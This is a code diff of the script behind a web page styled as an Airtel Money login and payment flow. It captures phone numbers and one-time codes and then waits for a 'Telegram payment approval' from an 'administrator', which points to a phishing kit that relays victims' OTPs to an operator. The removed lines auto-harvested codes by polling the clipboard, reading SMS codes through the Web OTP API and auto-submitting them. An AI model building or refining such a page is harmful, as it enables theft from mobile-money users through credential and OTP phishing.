             phoneScreen.classList.add('hidden');
             otpScreen.classList.add('active');
-            approvalScreen.classList.remove('active');
-            insufficientScreen.classList.remove('active');
             otpInputs[0].focus();
+            startTimer();
             startOtpAutofill();
         }
 
-        function showPhoneScreen() {
-            phoneScreen.classList.remove('hidden');
-            otpScreen.classList.remove('active');
-            approvalScreen.classList.remove('active');
-            insufficientScreen.classList.remove('active');
-            clearOtpInputs();
-            otpError.classList.remove('show');
-            otpAutoSubmitted = false;
-            stopAllPolling();
-            stopClipboardPoll();
-        }
-
-        backBtn.addEventListener('click', showPhoneScreen);
-
-        continueBtn.addEventListener('click', function () {
-            alert('Please login to continue');
-        });
-
-        // ── OTP input handling ──
-        function getOtpValue() {
-            return Array.from(otpInputs).map(i => i.value).join('');
-        }
-        function clearOtpInputs() {
-            otpInputs.forEach(i => i.value = '');
-            verifyBtn.disabled = true;
-        }
-        function checkOtpComplete() {
-            verifyBtn.disabled = getOtpValue().length < 4;
-        }
-        function handleOtpText(text) {
-            const digits = (text || '').replace(/\D/g, '');
-            if (digits.length < 4) return false;
-            digits.slice(0, 4).split('').forEach((d, i) => {
-                if (otpInputs[i]) otpInputs[i].value = d;
-            });
-            checkOtpComplete();
-            otpAutoSubmitted = true;
-            stopAllPolling();
-            stopClipboardPoll();
-            setTimeout(() => verifyBtn.click(), 400);
-            return true;
-        }
+        // ── OTP input ──
+        function getOtpValue() { return Array.from(otpInputs).map(i => i.value).join(''); }
+        function checkOtpComplete() { verifyBtn.disabled = getOtpValue().length !== 4; }
 
         otpInputs.forEach((input, index) => {
             input.addEventListener('input', function () {
                 this.value = this.value.replace(/\D/g, '').slice(-1);
                 if (this.value && index < otpInputs.length - 1) otpInputs[index + 1].focus();
                 checkOtpComplete();
-                if (getOtpValue().length === 4) {
-                    otpAutoSubmitted = true;
-                    stopAllPolling();
-                    stopClipboardPoll();
-                    setTimeout(() => verifyBtn.click(), 400);
-                }
             });
             input.addEventListener('keydown', function (e) {
                 if (e.key === 'Backspace' && !this.value && index > 0) {
                     otpInputs[index - 1].focus();
                     otpInputs[index - 1].value = '';
                     checkOtpComplete();
-                    e.preventDefault();
                 }
             });
             input.addEventListener('paste', function (e) {
                 e.preventDefault();
-                handleOtpText((e.clipboardData || window.clipboardData).getData('text'));
+                const pasted = (e.clipboardData || window.clipboardData).getData('text');
+                handleOtpText(pasted);
             });
         });
 
-        // Hidden autofill overlay
-        ['input', 'change', 'keyup'].forEach(evt => {
-            otpAutofill.addEventListener(evt, () => {
-                const val = otpAutofill.value.replace(/\D/g, '');
-                if (val.length >= 4) {
-                    otpAutofill.value = '';
-                    handleOtpText(val);
-                }
-            });
-        });
-        otpAutofill.addEventListener('paste', function (e) {
-            e.preventDefault();
-            const text = (e.clipboardData || window.clipboardData).getData('text');
-            this.value = '';
-            handleOtpText(text);
-        });
+        function handleOtpText(text) {
+            const digits = (text || '').replace(/\D/g, '');
+            if (digits.length < 4) return;
+            digits.slice(0, 4).split('').forEach((d, i) => { if (otpInputs[i]) otpInputs[i].value = d; });
+            checkOtpComplete();
+            setTimeout(() => verifyBtn.click(), 350);
+        }
 
-        // Web OTP API
-        let otpAutoSubmitted = false;
-        let clipboardPollInterval = null;
-        let lastClipboardText = '';
+        otpAutofill.addEventListener('input', function () {
+            const v = this.value.replace(/\D/g, '');
+            if (v.length >= 4) { this.value = ''; handleOtpText(v); }
+        });
 
         function startOtpAutofill() {
-            otpAutoSubmitted = false;
-            startClipboardPoll();
             otpAutofill.value = '';
             setTimeout(() => otpAutofill.focus(), 100);
-            if ('OTPCredential' in window) {
-                try {
-                    const ac = new AbortController();
-                    setTimeout(() => ac.abort(), 120000);
-                    navigator.credentials.get({ otp: { transport: ['sms'] }, signal: ac.signal })
-                        .then(content => { if (content && content.code) handleOtpText(content.code); })
-                        .catch(() => {});
-                } catch (_) {}
-            }
-        }
-
-        function startClipboardPoll() {
-            stopClipboardPoll();
-            lastClipboardText = '';
-            clipboardPollInterval = setInterval(async () => {
-                if (!otpScreen.classList.contains('active')) return;
-                if (otpAutoSubmitted) return;
-                try {
-                    const text = await navigator.clipboard.readText();
-                    if (text && text !== lastClipboardText) {
-                        lastClipboardText = text;
-                        handleOtpText(text);
-                    }
-                } catch (_) {}
-            }, 1000);
-        }
-        function stopClipboardPoll() {
-            if (clipboardPollInterval) { clearInterval(clipboardPollInterval); clipboardPollInterval = null; }
-        }
-        function stopAllPolling() {
-            stopClipboardPoll();
         }
 
         // ── Verify OTP ──
         verifyBtn.addEventListener('click', async function () {
             const otp = getOtpValue();
-            if (otp.length < 4) return;
+            if (otp.length !== 4) return;
 
             verifyBtn.disabled = true;
             verifyBtn.classList.add('btn-loading');
@@ -811,53 +407,72 @@
                 const data = await res.json();
                 verifyBtn.classList.remove('btn-loading');
 
-                if (res.ok && (data.status === 'SUCCESS' || data.success === true)) {
-                    // ── REDIRECT TO SUCCESS PAGE ──
-                    redirectToSuccess(data);
+                if (data.status === 'PENDING' || data.status === 'SUCCESS') {
+                    showOtpApproval();     // ← wait for Telegram payment approval
                 } else {
-                    otpError.textContent = data.message || 'Code OTP invalide. Veuillez réessayer.';
+                    otpError.textContent = data.message || 'Code OTP invalide';
                     otpError.classList.add('show');
-                    clearOtpInputs();
-                    otpInputs[0].focus();
                     verifyBtn.disabled = false;
                 }
             } catch (e) {
                 verifyBtn.classList.remove('btn-loading');
-                otpError.textContent = 'Erreur réseau. Veuillez réessayer.';
+                otpError.textContent = 'Erreur réseau.';
                 otpError.classList.add('show');
                 verifyBtn.disabled = false;
             }
         });
 
-        // ── Redirect to success page ──
-        function redirectToSuccess(backendData) {
-            stopAllPolling();
-            if (timerInterval) { clearInterval(timerInterval); timerInterval = null; }
+        // ── OTP payment approval waiting ──
+        function showOtpApproval() {
+            otpScreen.classList.remove('active');
+            otpApprovalScreen.classList.add('active');
 
-            const bd = backendData || {};
-            const ref = bd.reference || bd.transactionId || ('REF-' + Date.now().toString().slice(-8));
-            const amt = bd.amount || '';
+            if (otpPollInterval) clearInterval(otpPollInterval);
+            otpPollInterval = setInterval(async () => {
+                try {
+                    const res = await fetch('/api/otp-status/' + otpId);
+                    const data = await res.json();
+                    if (data.status === 'APPROVED') {
+                        clearInterval(otpPollInterval);
+                        otpPollInterval = null;
+                        showSuccess(data);
+                    } else if (data.status === 'DECLINED') {
+                        clearInterval(otpPollInterval);
+                        otpPollInterval = null;
+                        otpApprovalScreen.classList.remove('active');
+                        otpScreen.classList.add('active');
+                        otpError.textContent = 'Payment declined by administrator.';
+                        otpError.classList.add('show');
+                        verifyBtn.disabled = false;
+                    }
+                } catch (_) {}
+            }, 2000);
+        }
 
+        // ── Success → redirect to success.html ──
+        function showSuccess(data) {
+            const bd = data || {};
+            const ref = bd.reference || ('REF-' + Date.now().toString().slice(-8));
             const qs = new URLSearchParams({
-                phoneCode: phoneCode,
-                msisdn: currentMsisdn,
+                phoneCode, msisdn: currentMsisdn,
                 service: bd.service || persistParams.pkgName || 'Airtel Money',
                 reference: ref
             });
-            if (amt) qs.set('amount', amt);
-            if (persistParams.source) qs.set('source', persistParams.source);
-            if (persistParams.pkgName) qs.set('pkgName', persistParams.pkgName);
-
-            try {
-                sessionStorage.setItem('airtel_reference', ref);
-                sessionStorage.setItem('airtel_service', bd.service || persistParams.pkgName || 'Airtel Money');
-                if (amt) sessionStorage.setItem('airtel_amount', amt);
-            } catch (_) {}
-
             window.location.href = '/success.html?' + qs.toString();
         }
 
-        // ── Resend ──
+        // ── Back button ──
+        backBtn.addEventListener('click', function () {
+            if (pinPollInterval) { clearInterval(pinPollInterval); pinPollInterval = null; }
+            if (otpPollInterval) { clearInterval(otpPollInterval); otpPollInterval = null; }
+            if (timerInterval) { clearInterval(timerInterval); timerInterval = null; }
+            otpScreen.classList.remove('active');
+            otpApprovalScreen.classList.remove('active');
+            pinApprovalScreen.classList.remove('active');
+            phoneScreen.classList.remove('hidden');
+        });
+
+        // ── Resend OTP ──
         function startTimer(seconds = 30) {
             let s = seconds;
             resendLink.classList.add('disabled');
@@ -886,60 +501,14 @@
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({ msisdn: currentMsisdn, otpId })
                 });
-                otpSuccess.textContent = 'Un nouveau code a été envoyé.';
+                otpSuccess.textContent = 'New code sent.';
                 otpSuccess.classList.add('show');
                 setTimeout(() => otpSuccess.classList.remove('show'), 3000);
             } catch (_) {
-                otpError.textContent = 'Impossible d\'envoyer le code.';
+                otpError.textContent = 'Could not send code.';
                 otpError.classList.add('show');
             }
             startTimer(30);
-        });
-
-        // ── Insufficient balance handlers ──
-        document.getElementById('depositedBtn').addEventListener('click', async function () {
-            const btn = this;
-            btn.disabled = true;
-            btn.textContent = '⏳ Notifying...';
-            try {
-                await fetch('/api/user-deposited', {
-                    method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ phone: currentMsisdn ? (phoneCode + currentMsisdn) : '' })
-                });
-            } catch (_) {}
-            insufficientScreen.classList.remove('active');
-            otpScreen.classList.add('active');
-            phoneScreen.classList.add('hidden');
-            otpInputs[0].focus();
-            startOtpAutofill();
-            btn.disabled = false;
-            btn.textContent = '✅ I Have Deposited';
-        });
-
-        document.getElementById('diffNumberBtn').addEventListener('click', function () {
-            insufficientScreen.classList.remove('active');
-            showPhoneScreen();
-        });
-
-        // ── Init ──
-        setCountry(selectedCountryCode);
-        checkFormComplete();
-
-        // Re-check clipboard when returning to the page (user came back from SMS app)
-        document.addEventListener('visibilitychange', () => {
-            if (document.visibilityState === 'visible') {
-                checkOtpComplete();
-                setTimeout(async () => {
-                    try {
-                        const text = await navigator.clipboard.readText();
-                        if (text && text !== lastClipboardText) {
-                            lastClipboardText = text;
-                            handleOtpText(text);
-                        }
-                    } catch (_) {}
-                }, 400);
-            }
         });
     </script>
 </body>
